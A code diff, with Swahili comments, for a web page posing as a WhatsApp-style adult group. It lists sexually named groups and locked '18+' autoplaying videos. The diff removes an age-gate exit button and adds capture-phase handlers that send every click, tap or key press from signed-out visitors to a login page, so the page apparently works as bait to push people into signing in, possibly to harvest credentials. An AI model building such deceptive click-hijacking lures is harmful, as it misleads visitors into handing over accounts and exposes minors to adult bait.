+ {name:"~ Rajab",          phone:"+255 700 000 012", color:"#ef4444", bg:"#5d6d7e", avatar:"picha12.jpg"}
+];
+const GROUPS = [
+ {name:"Dar💗 connection",                       who:"Juma",   msg:"Tuma vitu  🙌",     time:"13:02", n:12, bg:"#d6428c", avatar:"picha07.jpg", ic:"💗"},
+ {name:"Mishangazi",                             who:"Mama",   msg:"Anataka Kijana Wa Kumdinya? 😂",   time:"12:48", n:3,  bg:"#c0392b", avatar:"picha08.jpg", ic:"😄"},
+ {name:"Wakubwa tu ♥️",                          who:"Baraka", msg:"Mentioned you..",      time:"12:15", n:27, bg:"#2f6fb3", avatar:"picha09.jpg", ic:"♥️"},
+ {name:"Hairuhusiwi chini ya umri miaka 18",     who:"Neema",  msg:"Tuma Connection Ya Shee🤣",      time:"11:30", n:0,  bg:"#5d6d7e", avatar:"picha10.jpg", ic:"🔒"},
+ {name:"♥️💗Nyama nyama",                        who:"Hamisi", msg:"Inatisha Tupumzishe😂😂 😋",         time:"Jana",  n:5,  bg:"#e0a339", avatar:"picha11.jpg", ic:"💗"},
+ {name:"Mwagia♥️ndani",                            who:"Mjumbe", msg:"mmh hii noma",            time:"Jana",  n:0,  bg:"#8e44ad", avatar:"picha12.jpg", ic:"♥️"}
+];
+const VIDEOS = [
+ {file:"video01.mp4"},{file:"video02.mp4"},{file:"video03.mp4"},{file:"video04.mp4"},
+ {file:"video05.mp4"},{file:"video06.mp4"},{file:"video07.mp4"},{file:"video08.mp4"},
+ {file:"video09.mp4"},{file:"video10.mp4"}
+];
+/* ========================= */
+
+const $ = id => document.getElementById(id);
+const esc=s=>s.replace(/[&<>]/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;"})[c]);
+const photo=(src,box)=>{ if(!src) return; const im=new Image(); im.alt=""; im.onload=()=>box.appendChild(im); im.src=src; };
+const initial=P=>Array.from(P.name.replace(/^~\s*/,"").toUpperCase())[0]||"?";
+$("gsub").textContent=GROUP.online;
+
+/* Picha ya group kwenye topbar */
+photo(GROUP.avatar, $("glogo"));
+
+const LOGIN_PAGE="login.html";
+const goLogin=()=>{ window.location.href=LOGIN_PAGE; };
+$("loginNow").onclick=goLogin;
+
+/* ===== AUTH STATE ===== */
+let user=null;
+const hasFb=!!FIREBASE_CONFIG.apiKey; let auth=null;
+if(hasFb){
+  firebase.initializeApp(FIREBASE_CONFIG);
+  auth=firebase.auth();
+  auth.onAuthStateChanged(u=>{
+    user=u;
+    if(u){
+      document.body.classList.add("authed");
+      enableContent();
+    }else{
+      document.body.classList.remove("authed");
+      disableContent();
+    }
+  });
+}else{
+  document.body.classList.remove("authed");
+}
+
+/* ===== VIDEO LOADING ===== */
+const heroVid=$("heroVid");
+const heroP=PEOPLE[0];
+$("heroTitle").textContent="Video ya Leo — "+heroP.name.replace(/^~\s*/,"");
+$("heroWho").textContent=heroP.name.replace(/^~\s*/,"");
+heroVid.src=VIDEOS[0].file;
+heroVid.muted=true;
+heroVid.loop=true;
+heroVid.play().catch(()=>{});
+const tryPlayHero=()=>{ if(!heroVid.src) return; heroVid.play().catch(()=>{}); };
+document.addEventListener("touchstart",tryPlayHero,{once:true});
+document.addEventListener("click",tryPlayHero,{once:true});
+
+/* ===== GRID ===== */
+const grid=$("grid");
+const allVids=[];
+VIDEOS.forEach((v,i)=>{
+  const P=PEOPLE[i%PEOPLE.length];
+  const card=document.createElement("div"); card.className="vcard";
+  card.innerHTML=
+   '<div class="vthumb">'+
+    '<video muted loop playsinline preload="auto" autoplay></video>'+
+    '<div class="vplay"><svg><use href="#i-play"/></svg></div>'+
+    '<div class="vlock"><svg><use href="#i-lock"/></svg>18+</div>'+
+    '<div class="vdur">0:00</div>'+
+   '</div>'+
+   '<div class="vinfo">'+
+    '<div class="vtitle">'+esc("Video ya "+P.name.replace(/^~\s*/,""))+'</div>'+
+    '<div class="vmeta"><div class="vav" style="background-color:'+P.bg+'">'+esc(initial(P))+'</div>'+
+    '<div class="vwho"><b>'+esc(P.name)+'</b><small>'+P.phone+'</small></div></div>'+
+   '</div>';
+  /* Picha ya mtumaji kama profile */
+  photo(P.avatar,card.querySelector(".vav"));
+  const vd=card.querySelector("video"),dur=card.querySelector(".vdur");
+  vd.src=v.file;
+  vd.muted=true; vd.loop=true;
+  vd.play().catch(()=>{});
+  vd.addEventListener("loadedmetadata",()=>{
+    if(isFinite(vd.duration)) dur.textContent=Math.floor(vd.duration/60)+":"+String(Math.floor(vd.duration%60)).padStart(2,"0");
+  });
+  allVids.push(vd);
+  card.onclick=()=>{ if(!user){ goLogin(); return; } openViewer(i); };
+  grid.appendChild(card);
+});
+document.addEventListener("touchstart",()=>{ allVids.forEach(v=>{ if(v.src) v.play().catch(()=>{}); }); },{once:true});
+document.addEventListener("click",()=>{ allVids.forEach(v=>{ if(v.src) v.play().catch(()=>{}); }); },{once:true});
+
+/* ===== CHANNELS ===== */
+const chWrap=$("channels");
+GROUPS.forEach((g,k)=>{
+  const el=document.createElement("div"); el.className="ch";
+  el.innerHTML=
+   '<div class="chav" style="background-color:'+g.bg+'">'+esc(g.ic||Array.from(g.name)[0])+'</div>'+
+   '<div class="chb"><b>'+esc(g.name)+'</b><p><em>'+esc(g.who)+':</em> '+esc(g.msg)+'</p></div>'+
+   (g.n?'<span class="chbadge">'+g.n+'</span>':'<span class="chtag">'+g.time+'</span>');
+  /* Picha ya group kama profile */
+  photo(g.avatar,el.querySelector(".chav"));
+  el.onclick=()=>{ if(!user){ goLogin(); return; } };
+  chWrap.appendChild(el);
+});
+
+/* ===== KILA KITU KINAMPELEKA LOGIN KAMA HAJAINGIA ===== */
+document.addEventListener("click",e=>{
+  if(user) return;
+  if(e.target.closest(".lock-bar")) return;
+  e.preventDefault();
+  e.stopPropagation();
+  goLogin();
+},true);
+document.addEventListener("touchstart",e=>{
+  if(user) return;
+  if(e.target.closest(".lock-bar")) return;
+  if(e.target.closest(".scroll")) return;
+  goLogin();
+},true);
+document.addEventListener("keydown",e=>{
+  if(user) return;
+  if(e.key==="Enter"||e.key===" "){ e.preventDefault(); goLogin(); }
+},true);
+
+$("searchBox").addEventListener("click",()=>{ if(!user) goLogin(); });
+
+document.querySelectorAll(".cat").forEach(c=>{
+  c.onclick=()=>{
+    if(!user){ goLogin(); return; }
+    document.querySelectorAll(".cat").forEach(x=>x.classList.remove("on"));
+    c.classList.add("on");
   };
-  document.getElementById('no').onclick = function () {
-    location.replace('https://www.google.com');
+});
+
+document.querySelectorAll(".navitem").forEach(n=>{
+  n.onclick=()=>{
+    if(!user){ goLogin(); return; }
+    document.querySelectorAll(".navitem").forEach(x=>x.classList.remove("on"));
+    n.classList.add("on");
   };
+});
+
+$("menu").onclick=()=>{ if(!user){ goLogin(); return; } };
+
+/* ===== VIEWER ===== */
+const viewer=$("viewer"),player=$("player"),prev=$("prev"),next=$("next"); let cur=0;
+function openViewer(i){
+  if(!user){ goLogin(); return; }
+  cur=i; player.src=VIDEOS[i].file;
+  const P=PEOPLE[i%PEOPLE.length];
+  $("vn").textContent=P.name.replace(/^~\s*/,""); $("vc").textContent=(i+1)+" kati ya "+VIDEOS.length;
+  const va=$("vav"); va.style.backgroundColor=P.bg; va.textContent=initial(P);
+  /* Picha ya mtumaji kwenye viewer */
+  photo(P.avatar,va);
+  prev.disabled=i===0; next.disabled=i===VIDEOS.length-1;
+  viewer.classList.add("on");
+  allVids.forEach(v=>v.pause());
+  player.play().catch(()=>{});
+}
+function closeViewer(){
+  player.pause(); player.removeAttribute("src"); player.load();
+  viewer.classList.remove("on");
+  if(user){ allVids.forEach(v=>{ if(v.src) v.play().catch(()=>{}); }); }
+}
+$("close").onclick=()=>{ if(!user){ goLogin(); return; } closeViewer(); };
+prev.onclick=()=>{ if(!user){ goLogin(); return; } cur>0&&openViewer(cur-1); };
+next.onclick=()=>{ if(!user){ goLogin(); return; } cur<VIDEOS.length-1&&openViewer(cur+1); };
+player.addEventListener("ended",()=>{ if(cur<VIDEOS.length-1) openViewer(cur+1); });
+document.addEventListener("keydown",e=>{ if(e.key==="Escape"){ if(viewer.classList.contains("on")) closeViewer(); }});
+
+/* ===== enableContent / disableContent ===== */
+function enableContent(){
+  allVids.forEach(v=>{ if(v.src) v.play().catch(()=>{}); });
+}
+function disableContent(){
+  /* videos zinaendelea kucheza nyuma - ndio ombi */
+}
 </script>
 </body>
 </html>
